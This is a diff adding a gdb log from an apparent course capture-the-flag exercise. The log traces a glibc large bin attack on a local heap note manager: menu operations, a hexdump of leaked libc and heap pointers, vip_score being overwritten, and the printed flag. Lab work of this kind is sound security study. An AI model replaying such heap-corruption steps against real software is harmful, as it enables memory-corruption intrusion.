@@ -1,0 +1,201 @@
+################ gdb 断在 check_vip()：观察 vip_score 被 large bin attack 改写 ################
+
+### 输入来源：/mnt/f/软件系统与安全/_exp2_work/2b_assigned/assets/challenge_exp_input.bin（exp.py --record-input 记录的真实发送字节）
+### 说明：gdb 默认关闭 ASLR，重放时地址与 exp 那一次不同；
+###       被写入 p1->fd/bk 的旧地址在 smallest 分支中不会被解引用，因此攻击仍然成立。
+
+$ gdb -q -batch -x gdb/challenge_vip.gdb ./challenge
+Breakpoint 1 at 0x401746: file challenge.c, line 149.
+[Thread debugging using libthread_db enabled]
+Using host libthread_db library "/lib/x86_64-linux-gnu/libthread_db.so.1".
+
+=================================================================
+ NoteVault v1.0 - a small heap note manager
+ Reach VIP score >= 0x10000 to unlock the hidden flag.
+=================================================================
+
+========= NoteVault v1.0 =========
+[1] add note
+[2] edit note
+[3] delete note
+[4] show note
+[5] vip center
+[6] exit
+> [*] vip_score = 0 (0x0)
+[*] threshold = 65536 (0x10000)
+[gdb] check_vip: vip_score = 0 (0x0)    notes[0].ptr = (nil)    notes[2].ptr = (nil)
+[gdb] check_vip: vip_score = 0 (0x0)    notes[0].ptr = (nil)    notes[2].ptr = (nil)
+
+========= NoteVault v1.0 =========
+[1] add note
+[2] edit note
+[3] delete note
+[4] show note
+[5] vip center
+[6] exit
+> index: size: content len: content: [+] note added
+[gdb] check_vip: vip_score = 0 (0x0)    notes[0].ptr = 0x4052a0    notes[2].ptr = (nil)
+
+========= NoteVault v1.0 =========
+[1] add note
+[2] edit note
+[3] delete note
+[4] show note
+[5] vip center
+[6] exit
+> index: size: content len: content: [+] note added
+[gdb] check_vip: vip_score = 0 (0x0)    notes[0].ptr = 0x4052a0    notes[2].ptr = (nil)
+
+========= NoteVault v1.0 =========
+[1] add note
+[2] edit note
+[3] delete note
+[4] show note
+[5] vip center
+[6] exit
+> index: size: content len: content: [+] note added
+[gdb] check_vip: vip_score = 0 (0x0)    notes[0].ptr = 0x4052a0    notes[2].ptr = 0x4056f0
+
+========= NoteVault v1.0 =========
+[1] add note
+[2] edit note
+[3] delete note
+[4] show note
+[5] vip center
+[6] exit
+> index: size: content len: content: [+] note added
+[gdb] check_vip: vip_score = 0 (0x0)    notes[0].ptr = 0x4052a0    notes[2].ptr = 0x4056f0
+
+========= NoteVault v1.0 =========
+[1] add note
+[2] edit note
+[3] delete note
+[4] show note
+[5] vip center
+[6] exit
+> index: [+] note deleted
+[gdb] check_vip: vip_score = 0 (0x0)    notes[0].ptr = 0x4052a0    notes[2].ptr = 0x4056f0
+
+========= NoteVault v1.0 =========
+[1] add note
+[2] edit note
+[3] delete note
+[4] show note
+[5] vip center
+[6] exit
+> index: size: content len: content: [+] note added
+[gdb] check_vip: vip_score = 0 (0x0)    notes[0].ptr = 0x4052a0    notes[2].ptr = 0x4056f0
+
+========= NoteVault v1.0 =========
+[1] add note
+[2] edit note
+[3] delete note
+[4] show note
+[5] vip center
+[6] exit
+> index: [+] note deleted
+[gdb] check_vip: vip_score = 0 (0x0)    notes[0].ptr = 0x4052a0    notes[2].ptr = 0x4056f0
+
+========= NoteVault v1.0 =========
+[1] add note
+[2] edit note
+[3] delete note
+[4] show note
+[5] vip center
+[6] exit
+> index: note[0] size=1064
+0000: d0 b0 e1 f7 ff 7f 00 00 d0 b0 e1 f7 ff 7f 00 00 
+0010: 90 52 40 00 00 00 00 00 90 52 40 00 00 00 00 00 
+0020: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0030: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0040: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0050: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0060: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0070: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0080: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0090: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+00a0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+00b0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+00c0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+00d0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+00e0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+00f0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0100: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0110: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0120: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0130: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0140: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0150: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0160: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0170: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0180: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0190: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+01a0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+01b0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+01c0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+01d0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+01e0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+01f0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0200: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0210: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0220: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0230: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0240: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0250: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0260: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0270: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0280: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0290: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+02a0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+02b0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+02c0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+02d0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+02e0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+02f0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0300: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0310: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0320: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0330: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0340: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0350: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0360: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0370: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0380: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0390: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+03a0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+03b0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+03c0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+03d0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+03e0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+03f0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0400: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0410: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+0420: 30 04 00 00 00 00 00 00 
+[gdb] check_vip: vip_score = 0 (0x0)    notes[0].ptr = 0x4052a0    notes[2].ptr = 0x4056f0
+
+========= NoteVault v1.0 =========
+[1] add note
+[2] edit note
+[3] delete note
+[4] show note
+[5] vip center
+[6] exit
+> index: new content len: new content: [+] note edited
+[gdb] check_vip: vip_score = 0 (0x0)    notes[0].ptr = 0x4052a0    notes[2].ptr = 0x4056f0
+
+========= NoteVault v1.0 =========
+[1] add note
+[2] edit note
+[3] delete note
+[4] show note
+[5] vip center
+[6] exit
+> index: size: content len: content: [+] note added
+[gdb] check_vip: vip_score = 4216544 (0x4056e0)    notes[0].ptr = 0x4052a0    notes[2].ptr = 0x4056f0
+
+[+] VIP check passed! vip_score = 4216544 (0x4056e0) >= 0x10000
+[+] You are our VIP now. Here is the flag:
+[+] flag: flag{L4rge_B1n_4tt4ck_1n_gl1bc_2.35_NoteVault}
+
+[Inferior 1 (process 4105) exited normally]
+[exit code: 0]
